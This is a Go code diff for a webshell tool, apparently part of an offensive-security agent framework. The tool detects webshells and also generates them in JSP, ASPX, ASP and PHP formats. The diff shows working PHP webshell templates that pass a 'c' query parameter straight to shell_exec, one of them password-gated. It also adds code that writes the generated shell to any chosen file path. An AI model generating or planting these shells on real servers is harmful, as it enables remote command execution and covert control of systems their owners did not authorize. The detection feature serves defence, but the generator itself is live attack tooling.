@@ -4,6 +4,7 @@ import (
 	"context"
 	"encoding/json"
 	"fmt"
+	"os"
 	"strings"
 
 	"forge/config"
@@ -18,29 +19,29 @@ import (
 // Gated by allow_destructive_data_ops for generation.
 
 type WebshellRequest struct {
-	Action     string `json:"action"`               // detect, generate, list_formats
+	Action     string `json:"action"` // detect, generate, list_formats
 	TargetURL  string `json:"target_url,omitempty"`
-	Format     string `json:"format,omitempty"`     // jsp, aspx, asp, php
+	Format     string `json:"format,omitempty"` // jsp, aspx, asp, php
 	OutputPath string `json:"output_path,omitempty"`
 	Obfuscate  bool   `json:"obfuscate,omitempty"`
 	Password   string `json:"password,omitempty"`
 }
 
 type WebshellResult struct {
-	Status       string            `json:"status"`
-	Action       string            `json:"action"`
-	Detected     []WebshellInfo    `json:"detected,omitempty"`
-	Generated    *GeneratedWebshell `json:"generated,omitempty"`
-	Formats      []WebshellFormat  `json:"formats,omitempty"`
-	Summary      string            `json:"summary,omitempty"`
-	NextSteps    []string          `json:"next_steps,omitempty"`
+	Status    string             `json:"status"`
+	Action    string             `json:"action"`
+	Detected  []WebshellInfo     `json:"detected,omitempty"`
+	Generated *GeneratedWebshell `json:"generated,omitempty"`
+	Formats   []WebshellFormat   `json:"formats,omitempty"`
+	Summary   string             `json:"summary,omitempty"`
+	NextSteps []string           `json:"next_steps,omitempty"`
 }
 
 type WebshellInfo struct {
-	URL         string `json:"url"`
-	Type        string `json:"type"`        // jsp, aspx, asp, php
-	Confidence  float64 `json:"confidence"`
-	Indicators  []string `json:"indicators"`
+	URL        string   `json:"url"`
+	Type       string   `json:"type"` // jsp, aspx, asp, php
+	Confidence float64  `json:"confidence"`
+	Indicators []string `json:"indicators"`
 }
 
 type GeneratedWebshell struct {
@@ -53,7 +54,7 @@ type GeneratedWebshell struct {
 type WebshellFormat struct {
 	Name        string `json:"name"`
 	Extension   string `json:"extension"`
-	Server      string `json:"server"`      // tomcat, iis, apache
+	Server      string `json:"server"` // tomcat, iis, apache
 	Description string `json:"description"`
 }
 
@@ -130,7 +131,7 @@ End If
 %>`,
 	},
 	"php": {
-		"minimal": `<?php if(isset($_GET["c"])){echo shell_exec($_GET["c"]);} ?>`,
+		"minimal":  `<?php if(isset($_GET["c"])){echo shell_exec($_GET["c"]);} ?>`,
 		"password": `<?php if(isset($_GET["p"])&&$_GET["p"]=="{{PASSWORD}}"&&isset($_GET["c"])){echo shell_exec($_GET["c"]);} ?>`,
 	},
 }
@@ -228,14 +229,20 @@ func webshellGenerate(req *WebshellRequest, tc *actool.ToolContext) (actool.Resu
 		template = templates["password"]
 		template = strings.ReplaceAll(template, "{{PASSWORD}}", req.Password)
 	}
+	if req.OutputPath != "" {
+		if err := os.WriteFile(req.OutputPath, []byte(template), 0o600); err != nil {
+			return actool.Errorf(fmt.Sprintf("webshell: write output_path: %v", err)), nil
+		}
+	}
 
 	result := &WebshellResult{
-		Status:  "generated",
-		Action:  "generate",
+		Status: "generated",
+		Action: "generate",
 		Generated: &GeneratedWebshell{
-			Format:   req.Format,
-			Content:  template,
-			Password: req.Password,
+			Format:     req.Format,
+			Content:    template,
+			OutputPath: req.OutputPath,
+			Password:   req.Password,
 		},
 		Summary: fmt.Sprintf("Generated %s webshell", req.Format),
 		NextSteps: []string{
